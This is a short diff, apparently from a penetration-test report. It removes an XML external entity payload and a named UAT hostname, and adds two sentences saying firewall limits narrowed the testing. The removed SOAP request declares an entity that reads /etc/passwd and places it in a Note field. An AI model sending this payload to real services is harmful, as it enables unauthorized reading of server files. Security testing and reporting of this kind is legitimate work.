@@ -1,11 +1,2 @@
-<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
-<s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/">
-  <s:Body>
-    <QueryProfileRequest>
-      <Note>&xxe;</Note>
-    </QueryProfileRequest>
-  </s:Body>
-</s:Envelope>
-
-
-secure-passport-uat-ny.ms.com
+The penetration test was conducted under firewall restrictions that limited network reachability and payload execution.
+As a result, certain tests such as unrestricted port scanning, advanced exploitation attempts, and complete backend service testing could not be performed.
